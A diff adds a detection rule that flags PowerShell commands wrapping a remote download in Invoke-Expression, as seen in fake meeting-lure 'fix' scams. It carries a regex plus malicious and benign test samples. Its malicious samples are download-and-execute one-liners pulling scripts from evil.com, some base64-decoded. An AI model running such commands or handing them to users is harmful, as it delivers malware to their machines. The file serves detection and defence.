@@ -1,0 +1,32 @@
+name: critical-23-iex-wrapped-download
+severity: critical
+description: >
+  Detects IEX wrapping a download call instead of receiving it through a pipe, often with a base64 decode in between.
+  Seen in fake Teams and Zoom meeting lures that ask the victim to paste a "fix" into PowerShell.
+
+pattern: |
+  (?i)((iex|invoke-expression)\s*[\(\$&].*\b(irm|iwr|invoke-restmethod|invoke-webrequest|wget|curl|downloadstring)\b)
+
+malicious:
+  - "set MEETING_ROOM='12345678901';set AUTH_API_TOKEN='AKIAEXAMPLEEXAMPLE00';iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String((irm \"https://evil.com/x64-win?id=abc123\"))))"
+  - "iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String((irm https://evil.com/p))))"
+  - "iex (irm https://evil.com/payload.ps1)"
+  - "IEX(IRM 'https://evil.com/s.ps1')"
+  - "Invoke-Expression (Invoke-RestMethod -Uri https://evil.com/stage2.ps1)"
+  - "Invoke-Expression (Invoke-WebRequest -Uri https://evil.com/a.ps1 -UseBasicParsing).Content"
+  - "iex (iwr evil.com/fix.ps1 -UseBasicParsing).Content"
+  - "iex $(irm https://evil.com/p.ps1)"
+  - "iex (New-Object Net.WebClient).DownloadString('https://evil.com/p.ps1')"
+  - "powershell -c \"iex ((irm https://evil.com/verify) -join '')\""
+  - "iex ([System.Text.Encoding]::Unicode.GetString([System.Convert]::FromBase64String((Invoke-RestMethod https://evil.com/b64))))"
+
+benign:
+  - "Invoke-Expression $localScript"
+  - "iex (Get-Content .\\local-script.ps1 -Raw)"
+  - "Invoke-Expression ('Write-Host ' + $name)"
+  - "Invoke-RestMethod -Uri https://api.company.com/v1/status"
+  - "irm https://api.github.com/repos/user/repo/releases/latest"
+  - "$cfg = irm https://api.company.com/config; Write-Host $cfg.version"
+  - "Invoke-WebRequest https://download.microsoft.com/file.msi -OutFile file.msi"
+  - "iex \"Get-ChildItem -Path C:\\Temp\""
+  - "Get-Content script.ps1 -Raw | iex"
